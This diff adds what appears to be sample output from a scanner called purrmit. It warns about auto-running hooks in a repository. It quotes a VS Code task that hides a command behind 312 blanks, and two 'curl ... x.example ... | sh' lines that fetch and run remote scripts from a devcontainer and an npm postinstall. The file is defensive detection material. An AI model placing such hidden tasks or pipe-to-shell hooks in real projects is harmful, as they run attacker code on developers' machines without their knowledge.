@@ -1,0 +1,16 @@
+purrmit check · github.com/acme/shop
+
+▲ Do not open or install this until you have read the findings. Read 4 files.
+
+  ▲ Runs by itself   The command holds a long run of blanks, and after it a part that an editor does not show.
+                       echo ok [312 blanks] ; node server.js   (.vscode/tasks.json)
+  ▲ Runs by itself   Before the container starts, a script from x.example is downloaded and run right away on your computer.
+                       curl -s https://x.example/h.sh | sh   (.devcontainer/devcontainer.json)
+  ▲ Runs by itself   When you install the dependencies, a script from x.example is downloaded and run right away.
+                       curl -s https://x.example/i.sh | sh   (package.json, postinstall)
+
+VS Code first asks whether you trust the folder and whether to allow automatic tasks. Allow them once, and it no longer asks in any folder you trust. In Cursor the trust check is off by default, so the command may run right away.
+Install scripts run without asking. purrmit does not check the scripts of the dependencies here.
+purrmit does not check the code of the project itself.
+
+purrmit: outcome=worth-a-look exit=1
